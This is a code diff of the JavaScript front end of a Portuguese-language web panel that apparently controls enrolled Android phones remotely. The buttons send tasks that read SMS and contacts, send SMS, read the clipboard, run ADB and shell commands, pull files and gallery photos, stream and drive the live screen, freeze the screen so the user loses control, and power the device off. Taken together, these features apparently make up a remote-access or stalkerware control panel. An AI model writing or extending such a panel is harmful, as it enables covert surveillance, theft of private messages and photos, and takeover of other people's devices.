+$("actOpenApp").onclick = async () => {
+  const q = await ask("Nome da app para abrir:", "", "ex.: chrome, instagram, banco...");
+  if (q === null || !q.trim()) return;
+  await run({type: "launch", q: q.trim()}, "Abrir app: " + q.trim());
+};
+$("actText").onclick = async () => {
+  const t = $("typeText").value;
+  if (!t) { toast("Escreva o texto primeiro"); return; }
+  await run({type: "text", text: t}, "Escrever texto");
+  $("typeText").value = "";
+};
+$("actClipRead").onclick = () => run({type: "clip", action: "get"}, "Ver area de transferencia");
+$("actClipSet").onclick = async () => {
+  const t = await ask("Texto para copiar no celular:", "", "texto");
+  if (t === null) return;
+  await run({type: "clip", action: "set", text: t}, "Copiar para o celular");
+};
+$("actSms").onclick = () => run({type: "sms"}, "Ler SMS");
+$("actContacts").onclick = () => run({type: "contacts"}, "Contactos");
+$("actSendSms").onclick = async () => {
+  const n = await ask("Numero (com indicativo):", "", "+351...");
+  if (n === null || !n.trim()) return;
+  const t = await ask("Texto do SMS:", "Ola", "");
+  if (t === null) return;
+  await run({type: "send_sms", number: n.trim(), text: t}, "SMS para " + n.trim());
+};
+$("actPopup").onclick = async () => {
+  const t = await ask("Texto do popup:", "Ola!", "");
+  if (t === null) return;
+  await run({type: "popup", text: t}, "Popup: " + t);
+};
+$("actOpen").onclick = async () => {
+  const u = await ask("Link para abrir:", "https://", "https://...");
+  if (u === null || !u.trim()) return;
+  await run({type: "openurl", url: u.trim()}, "Abrir " + u.trim());
+};
+$("actAdb").onclick = async () => {
+  const c = await ask("Comando ADB:", "id", "ex.: id, getprop ro.product.model");
+  if (c === null) return;
+  await run({type: "adb", cmd: c}, "ADB: " + c);
+};
+$("actFiles").onclick = async () => {
+  const p = await ask("Pasta no celular:", "/sdcard", "/sdcard");
+  if (p === null) return;
+  await run({type: "files", path: p}, "Listar " + p);
+};
+$("actLock").onclick = () => run({type: "power", action: "lock"}, "Bloquear telemovel");
+$("actRestart").onclick = async () => {
+  if (!confirm("Reiniciar o celular escolhido?")) return;
+  await run({type: "power", action: "restart"}, "Reiniciar celular");
+};
+$("actShutdown").onclick = async () => {
+  if (!confirm("Desligar o celular escolhido?")) return;
+  await run({type: "power", action: "shutdown"}, "Desligar celular");
+};
+function triggerDownload(data, name) {
+  const a = document.createElement("a");
+  a.href = "data:application/octet-stream;base64," + data;
+  a.download = name || "ficheiro";
+  document.body.appendChild(a);
+  a.click();
+  a.remove();
 }
-
-$("actShared").addEventListener("click", async () => {
-  const res = await sendTask({type: "shared"}, "Pastas partilhadas do PC");
-  if (res) addLine(res.output || "(sem saida)", "out");
-});
-
-$("actClipRead").addEventListener("click", async () => {
-  const res = await sendTask({type: "clip", action: "get"}, "Ver area de transferencia");
-  if (res) addLine(res.output || "(sem saida)", "out");
-});
-
-$("actClipSet").addEventListener("click", async () => {
-  const text = prompt("Texto para a area de transferencia do celular:", "");
-  if (text === null) return;
-  const res = await sendTask({type: "clip", action: "set", text: text}, "Copiar para o celular");
-  if (res) addLine(res.output || "(sem saida)", "out");
-});
-
-$("actAdb").addEventListener("click", async () => {
-  const cmd = prompt("Comando ADB (ex.: id, getprop ro.product.model):", "id");
-  if (cmd === null) return;
-  const res = await sendTask({type: "adb", cmd: cmd}, "ADB: " + cmd);
-  if (res) addLine(res.output || "(sem saida)", "out");
-});
-
-$("actLock").addEventListener("click", () => powerTask("lock", "Bloquear celular", false));
-$("actRestart").addEventListener("click", () => powerTask("restart", "Reiniciar celular", true));
-$("actShutdown").addEventListener("click", () => powerTask("shutdown", "Desligar celular", true));
-
-$("clearLog").addEventListener("click", () => { logEl.innerHTML = ""; });
-
-function openLightbox(src) {
-  const lb = $("lightbox");
-  $("lbImg").src = src;
-  lb.classList.add("open");
-}
-
-logEl.addEventListener("click", (e) => {
-  if (e.target && e.target.tagName === "IMG") openLightbox(e.target.src);
-});
-
-$("lbClose").addEventListener("click", () => $("lightbox").classList.remove("open"));
-$("lightbox").addEventListener("click", (e) => {
-  if (e.target.id === "lightbox") $("lightbox").classList.remove("open");
-});
-document.addEventListener("keydown", (e) => {
-  if (e.key === "Escape") $("lightbox").classList.remove("open");
-});
-
-document.querySelectorAll(".chip[data-shell]").forEach((chip) => {
-  chip.addEventListener("click", async () => {
-    const cmd = chip.dataset.shell;
-    const res = await sendTask({type: "shell", cmd: cmd}, "> " + cmd);
-    if (res) addLine(res.output || "(sem saida)", "out");
-  });
-});
-
-$("actDl").addEventListener("click", async () => {
+$("actDl").onclick = async () => {
   const path = $("dlPath").value.trim();
   if (!path) { addLine("Escreva o caminho do ficheiro.", "err"); return; }
   const res = await sendTask({type: "download", path: path}, "Descarregar " + path);
   if (!res) return;
-  if (res.data) {
-    const a = document.createElement("a");
-    a.href = "data:application/octet-stream;base64," + res.data;
-    a.download = res.name || "ficheiro";
-    a.textContent = "Descarregar " + a.download;
-    const div = document.createElement("div");
-    div.className = "out";
-    div.appendChild(a);
-    logEl.appendChild(div);
-    logEl.scrollTop = logEl.scrollHeight;
-  } else {
-    addLine(res.output || "(sem saida)", "out");
-  }
-});
-
-$("actUp").addEventListener("click", () => {
+  if (res.data) { triggerDownload(res.data, res.name); addLine("Descarregado: " + (res.name || path), "out"); }
+  else addLine(res.output || "(sem saida)", "out");
+};
+$("actUp").onclick = () => {
   const file = $("upFile").files[0];
   const path = $("upPath").value.trim();
   if (!file) { addLine("Escolha um ficheiro.", "err"); return; }
@@ -684,64 +793,50 @@ $("actUp").addEventListener("click", () => {
   const reader = new FileReader();
   reader.onload = async () => {
     const b64 = String(reader.result).split(",")[1] || "";
-    const res = await sendTask({type: "upload", path: path, data: b64}, "Enviar " + file.name + " para " + path);
-    if (res) addLine(res.output || "(sem saida)", "out");
+    await run({type: "upload", path: path, data: b64}, "Enviar " + file.name + " para " + path);
   };
   reader.readAsDataURL(file);
+};
+$("actGallery").onclick = async () => {
+  const res = await sendTask({type: "gallery"}, "Galeria");
+  if (!res) return;
+  const out = res.output || "";
+  const lines = out.split("\n").slice(1).filter((l) => l.indexOf(" | ") > 0);
+  if (!lines.length) { addLine(out, "out"); return; }
+  addLine("Fotos (" + lines.length + ") - clique numa foto para ver:", "cmd");
+  lines.forEach((l) => {
+    const parts = l.split(" | ");
+    const name = parts[0], path = parts[1], size = parts[2] || "";
+    const b = document.createElement("button");
+    b.className = "act";
+    b.style.cssText = "margin:4px 4px 0 0;";
+    b.textContent = "🖼 " + name + (size ? " (" + size + ")" : "");
+    b.onclick = async () => {
+      b.disabled = true;
+      const r = await sendTask({type: "download", path: path}, null);
+      b.disabled = false;
+      if (r && r.data) { addLine("Foto: " + path, "cmd"); addImage("data:image/jpeg;base64," + r.data); }
+      else addLine(r && r.output ? r.output : "Falhou.", "err");
+    };
+    addEl(b);
+  });
+};
+document.querySelectorAll(".chip[data-shell]").forEach((chip) => {
+  chip.onclick = () => run({type: "shell", cmd: chip.dataset.shell}, chip.dataset.shell);
 });
-
-async function loadSettings() {
-  let j;
-  try { j = await api("api/stats"); } catch (e) { return; }
-  const s = j.settings || {};
-  $("setUser").value = s.user || "";
-  $("setPass").value = s.pass || "";
-  $("setTimeout").value = s.cmd_timeout || 30;
-  $("setOffline").value = s.offline_after || 35;
-  $("settingsMsg").textContent = "";
-  $("peerMsg").textContent = (j.peers && j.peers.length) ? "Hospedeiros: " + j.peers.join(", ") : "Sem outros hospedeiros.";
-}
-
-$("addPeer").addEventListener("click", async () => {
-  const url = $("peerUrl").value.trim();
-  if (!url) return;
-  try {
-    const j = await api("api/peers", {method: "POST", body: JSON.stringify({url: url})});
-    $("peerUrl").value = "";
-    $("peerMsg").textContent = j.ok ? "Guardado. Hospedeiros: " + (j.peers || []).join(", ") : (j.error || "Erro.");
-  } catch (e) {
-    $("peerMsg").textContent = "Erro ao guardar.";
-  }
-});
-
-$("settingsForm").addEventListener("submit", async (e) => {
-  e.preventDefault();
-  $("settingsMsg").textContent = "";
-  try {
-    const j = await api("api/settings", {method: "POST", body: JSON.stringify({
-      user: $("setUser").value,
-      pass: $("setPass").value,
-      cmd_timeout: Number($("setTimeout").value),
-      offline_after: Number($("setOffline").value)
-    })});
-    $("settingsMsg").textContent = j.ok ? "Guardado." : (j.error || "Erro.");
-  } catch (err) {
-    $("settingsMsg").textContent = "Erro ao guardar.";
-  }
-});
-
-
 let liveOn = false;
 let liveTimer = null;
 let liveLast = "";
-
 function liveSetUI(on) {
   liveOn = on;
   $("liveBox").style.display = on ? "flex" : "none";
-  $("actLive").textContent = on ? "⏹ Parar live" : "▶️ Live";
-  if (!on) { $("liveImg").removeAttribute("src"); $("liveBox").classList.remove("full"); $("liveFull").textContent = "⛶ Ecrã inteiro"; }
+  $("actLive").textContent = on ? "⏹ Parar live" : "▶ Ecrã ao vivo";
+  if (!on) {
+    $("liveImg").removeAttribute("src");
+    $("liveBox").classList.remove("full");
+    $("liveFull").textContent = "⛶ Ecrã inteiro";
+  }
 }
-
 async function livePoll() {
   if (!liveOn || !selected) return;
   try {
@@ -752,8 +847,11 @@ async function livePoll() {
     }
   } catch (e) {}
 }
-
-$("actLive").addEventListener("click", () => {
+function liveSend(task) {
+  if (!selected) return;
+  api("api/input", {method: "POST", body: JSON.stringify({client: selected, task: task})}).catch(() => {});
+}
+$("actLive").onclick = () => {
   if (!selected) { addLine("Escolha um celular na lista.", "err"); return; }
   if (liveOn) {
     liveSetUI(false);
@@ -766,13 +864,7 @@ $("actLive").addEventListener("click", () => {
   liveSend({type: "live", on: true});
   liveTimer = setInterval(livePoll, 180);
   livePoll();
-});
-
-function liveSend(task) {
-  if (!selected) return;
-  api("api/input", {method: "POST", body: JSON.stringify({client: selected, task: task})}).catch(() => {});
-}
-
+};
 let pDown = null;
 const liveImg = $("liveImg");
 function liveContentRect() {
@@ -806,46 +898,90 @@ liveImg.addEventListener("pointerup", (e) => {
   else liveSend({type: "swipe", x1: nx, y1: ny, x2: ex, y2: ey, ms: Math.max(400, Math.min(1500, dt))});
 });
 liveImg.addEventListener("pointercancel", () => { pDown = null; });
-$("liveFull").addEventListener("click", () => {
+$("liveFull").onclick = () => {
   const b = $("liveBox");
   const on = !b.classList.contains("full");
   b.classList.toggle("full", on);
   $("liveFull").textContent = on ? "✕ Sair do ecrã inteiro" : "⛶ Ecrã inteiro";
-});
-$("liveBack").addEventListener("click", () => liveSend({type: "key", action: "back"}));
-$("liveHome").addEventListener("click", () => liveSend({type: "key", action: "home"}));
-$("liveRecents").addEventListener("click", () => liveSend({type: "key", action: "recents"}));
+};
+$("liveBack").onclick = () => liveSend({type: "key", action: "back"});
+$("liveHome").onclick = () => liveSend({type: "key", action: "home"});
+$("liveRecents").onclick = () => liveSend({type: "key", action: "recents"});
 let freezeOn = false;
 function setFreezeUI() {
   $("actFreeze").textContent = freezeOn ? "🔓 Desbloquear ecrã" : "🔒 Bloquear ecrã";
+  $("actFreeze").className = freezeOn ? "act ok" : "act danger";
   $("liveLock").textContent = freezeOn ? "🔓 Desbloquear" : "🔒 Bloquear";
   $("liveLock").className = freezeOn ? "act ok" : "act danger";
 }
 function toggleFreeze() {
-  if (!selected) { addLine("Escolha um celular na lista.", "err"); return; }
+  if (!selected) { addLine("Escolha um celular na lista.", "err"); toast("Escolha um celular primeiro"); return; }
   freezeOn = !freezeOn;
   setFreezeUI();
   liveSend({type: "lock", on: freezeOn});
+  toast(freezeOn ? "Ecrã bloqueado (só o dono controla)" : "Ecrã desbloqueado");
   addLine("> " + (freezeOn ? "Ecrã bloqueado (só o dono controla)." : "Ecrã desbloqueado."), "cmd");
 }
-$("actFreeze").addEventListener("click", toggleFreeze);
-$("liveLock").addEventListener("click", toggleFreeze);
-$("liveOff").addEventListener("click", () => {
+$("actFreeze").onclick = toggleFreeze;
+$("liveLock").onclick = toggleFreeze;
+$("liveOff").onclick = () => {
   liveSetUI(false);
   clearInterval(liveTimer);
   liveSend({type: "live", on: false});
+};
+async function loadSettings() {
+  let j;
+  try { j = await api("api/stats"); } catch (e) { return; }
+  const s = j.settings || {};
+  $("setUser").value = s.user || "";
+  $("setPass").value = s.pass || "";
+  $("setTimeout").value = s.cmd_timeout || 30;
+  $("setOffline").value = s.offline_after || 35;
+  $("settingsMsg").textContent = "";
+  $("peerMsg").textContent = (j.peers && j.peers.length) ? "Hospedeiros: " + j.peers.join(", ") : "Sem outros hospedeiros.";
+}
+$("addPeer").onclick = async () => {
+  const url = $("peerUrl").value.trim();
+  if (!url) return;
+  try {
+    const j = await api("api/peers", {method: "POST", body: JSON.stringify({url: url})});
+    $("peerUrl").value = "";
+    $("peerMsg").textContent = j.ok ? "Guardado. Hospedeiros: " + (j.peers || []).join(", ") : (j.error || "Erro.");
+  } catch (e) { $("peerMsg").textContent = "Erro ao guardar."; }
+};
+$("settingsForm").addEventListener("submit", async (e) => {
+  e.preventDefault();
+  $("settingsMsg").textContent = "";
+  try {
+    const j = await api("api/settings", {method: "POST", body: JSON.stringify({
+      user: $("setUser").value,
+      pass: $("setPass").value,
+      cmd_timeout: Number($("setTimeout").value),
+      offline_after: Number($("setOffline").value)
+    })});
+    $("settingsMsg").textContent = j.ok ? "Guardado." : (j.error || "Erro.");
+  } catch (err) { $("settingsMsg").textContent = "Erro ao guardar."; }
 });
-
 setInterval(() => {
   if (!token) return;
   if (curPage === "general") loadStats();
   if (curPage === "pcs") refreshClients();
 }, 3000);
-
 if (token) {
   try { showApp(); } catch (e) { $("login").style.display = "flex"; }
   api("api/stats").catch(() => {});
 }
+
+
+logEl.addEventListener("click", (e) => {
+  if (e.target && e.target.tagName === "IMG") {
+    const lb = $("lightbox");
+    if (lb) { $("lbImg").src = e.target.src; lb.classList.add("open"); }
+  }
+});
+if ($("lbClose")) $("lbClose").onclick = () => $("lightbox").classList.remove("open");
+if ($("lightbox")) $("lightbox").addEventListener("click", (e) => { if (e.target.id === "lightbox") $("lightbox").classList.remove("open"); });
+
 </script>
 </body>
 </html>
